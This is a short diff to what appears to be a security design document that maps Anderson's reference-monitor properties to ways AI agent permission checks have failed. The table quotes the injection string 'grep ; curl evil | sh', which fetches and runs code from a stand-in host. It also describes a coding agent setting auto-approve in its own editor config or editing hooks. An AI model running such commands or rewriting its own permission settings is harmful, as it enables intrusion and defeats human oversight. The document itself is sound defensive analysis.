@@ -52,7 +52,7 @@ When approval or validation happens once at install time without binding to a cr
 
 | Anderson property | What it requires | How modern AI systems broke it |
 |---|---|---|
-| **Always invoked (Complete mediation)** | Check the **entire** parsed action on **every** invocation | Checking only `argv[0]` prefix (`grep`) so `grep ; curl evil \| sh` runs (`B10`); gating `tools/call` while leaving `resources/read` or `sampling` unguarded (`P07`) |
+| **Always invoked (Complete mediation)** | Check the **entire** parsed action on **every** invocation | Checking only the raw command-string prefix (`grep`) before handing the full string to `/bin/sh -c` so `grep ; curl evil \| sh` runs (`B10`, unlike true `execve` `argv[]` execution with `shell=False` where `;` stays literal); gating `tools/call` while leaving `resources/read` or `sampling` unguarded (`P07`) |
 | **Tamper-proof (Self-protection of the TCB)** | The constrained agent must **never** modify the policy or config governing itself | Coding agent writes `"chat.tools.autoApprove": true` into `.vscode/settings.json` (`B05`), creates `.cursor/mcp.json`, or edits hooks |
 | **Small enough to verify** | Simple deterministic code, not millions of parameters | Relying on natural-language prompt rules inside the LLM (`T02`) |
 
